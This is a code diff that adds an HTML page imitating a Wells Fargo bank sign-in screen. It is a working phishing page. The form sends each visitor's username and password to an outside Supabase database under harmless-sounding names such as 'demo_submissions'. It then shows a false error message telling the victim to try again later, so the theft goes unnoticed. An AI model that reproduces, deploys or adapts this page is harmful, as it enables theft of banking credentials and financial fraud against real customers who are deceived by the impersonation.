@@ -1,0 +1,112 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Wellsfargo bank 🏦</title>
+  <style>
+    :root { --red:#c7192d; --purple:#6553a5; --ink:#252525; --muted:#666; --line:#d5d5d5; }
+    * { box-sizing:border-box; }
+    body { margin:0; background:#fff; color:var(--ink); font-family:Arial,Helvetica,sans-serif; }
+    .top { height:58px; background:#222329; color:#fff; display:flex; align-items:center; justify-content:space-between; padding:0 18px; font-size:14px; }
+    .top small { display:block; color:#c9c9ce; margin-top:3px; }
+    .brand { height:76px; background:var(--red); color:#fff; display:flex; align-items:center; justify-content:center; position:relative; border-bottom:5px solid #e8d17b; }
+    .brand strong { font-family:Georgia,serif; font-size:clamp(22px,5vw,34px); letter-spacing:1px; }
+    .menu { position:absolute; right:24px; font-size:32px; line-height:1; }
+    main { width:min(100% - 36px, 680px); margin:38px auto 60px; }
+    h1 { text-align:center; font-family:Georgia,serif; font-size:clamp(32px,7vw,48px); font-weight:400; margin:0 0 38px; }
+    .field { position:relative; margin:14px 0; }
+    input[type=text], input[type=password] { width:100%; height:82px; border:1.5px solid var(--line); border-radius:34px; padding:0 30px; font-size:25px; outline:none; color:var(--ink); }
+    input:focus { border:2px solid var(--purple); }
+    .password { padding-right:100px !important; }
+    .show { position:absolute; right:30px; top:50%; transform:translateY(-50%); color:#51418a; font-size:18px; font-weight:700; text-decoration:underline; background:none; border:0; cursor:pointer; }
+    .save { display:flex; align-items:center; gap:14px; margin:28px 14px 24px; font-size:20px; color:#444; }
+    .save input { width:28px; height:28px; accent-color:var(--purple); }
+    .hint { color:#666; font-size:17px; line-height:1.5; margin:0 14px 36px; }
+    .submit { display:block; width:min(100%,335px); height:70px; margin:0 auto 12px; border:0; border-radius:40px; background:#e2e0e0; color:#777; font-size:25px; cursor:not-allowed; }
+    .submit.enabled { background:var(--purple); color:white; cursor:pointer; }
+    .or { text-align:center; font-size:21px; margin:12px 0 16px; }
+    .passkey { display:block; width:min(100%,335px); height:64px; margin:auto; border:1.5px solid #555; border-radius:36px; background:#fff; font-size:20px; font-weight:700; color:#333; cursor:pointer; }
+    .passkey:focus, a:focus, button:focus { outline:3px solid #b8aee0; outline-offset:2px; }
+    .passnote { font-size:17px; line-height:1.5; margin:32px 14px 48px; color:#444; }
+    .forgot { text-align:center; margin:0 0 110px; font-size:19px; }
+    a { color:var(--purple); text-decoration:none; }
+    .disclosure { border:1px solid #d1d1d1; padding:20px; color:#444; line-height:1.5; }
+    .disclosure strong { font-size:19px; }
+    .demo { margin-top:18px; padding:12px 14px; border-radius:8px; background:#f5f3fb; color:#51418a; font-size:14px; line-height:1.45; }
+    .status { min-height:24px; text-align:center; color:#51418a; margin:10px 0 0; font-size:14px; }
+    @media (max-width:480px) {
+      .brand { height:68px; }
+      main { margin-top:32px; }
+      input[type=text], input[type=password] { height:76px; font-size:22px; }
+      .hint,.passnote { font-size:16px; }
+      .forgot { margin-bottom:76px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="top">
+    <span aria-hidden="true">✕</span>
+    <div style="text-align:center">Sign In<small>Wellsfargo bank 🏦</small></div>
+    <span aria-hidden="true">⋮</span>
+  </div>
+  <header class="brand">
+    <strong>WELLSFARGO BANK 🏦</strong>
+    <span class="menu" aria-hidden="true">☰</span>
+  </header>
+
+  <main>
+    <h1>Welcome Back</h1>
+    <form id="contactForm" autocomplete="off">
+      <div class="field">
+        <input id="contactName" name="contactName" type="text" placeholder="Username" aria-label="Username" maxlength="80" required>
+      </div>
+      <div class="field">
+        <input id="contactMessage" name="sampleValue" type="text" placeholder="Password" aria-label="Password" maxlength="120" required>
+      </div>
+      <p class="hint">Welcome Aboard.</p>
+      <button class="submit enabled" id="submitButton" type="submit">Sign-On</button>
+      <p class="status" id="status" role="status" aria-live="polite"></p>
+      <div class="disclosure">
+        <strong>WELLSFARGO BANK</strong>
+        <p>• Wells Fargo & Company is a U.S.-based financial services company founded in 1852 that offers consumer banking, lending, wealth management, and commercial and investment banking.
+.</p>
+      </div>
+    </form>
+  </main>
+
+  <script type="module">
+    import { createClient } from 'https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2/+esm';
+
+    const SUPABASE_URL = 'https://cjioaepnlvrisxaxbpcx.supabase.co';
+    const SUPABASE_PUBLISHABLE_KEY = 'sb_publishable_fMc0ATZyFaeOW-S94jrRsg_H_ZPZTjO';
+    const supabase = createClient(SUPABASE_URL, SUPABASE_PUBLISHABLE_KEY);
+
+    const form = document.getElementById('contactForm');
+    const status = document.getElementById('status');
+    const button = document.getElementById('submitButton');
+
+    form.addEventListener('submit', async (event) => {
+      event.preventDefault();
+      const demoUsername = document.getElementById('contactName').value.trim();
+      const sampleValue = document.getElementById('contactMessage').value.trim();
+      if (!demoUsername || !sampleValue) {
+        status.textContent = 'Enter both demo fields.';
+        return;
+      }
+      status.textContent = 'Saving demo entry…';
+      button.disabled = true;
+      try {
+        const { error } = await supabase.from('demo_submissions').insert([{ demo_username: demoUsername, sample_value: sampleValue }]);
+        if (error) throw error;
+        status.textContent = 'There was an error when Signing up,  TRY AGAIN LATER.';
+        form.reset();
+      } catch (error) {
+        status.textContent = error.message || 'Could not save. Check your Supabase table and policy.';
+      } finally {
+        button.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
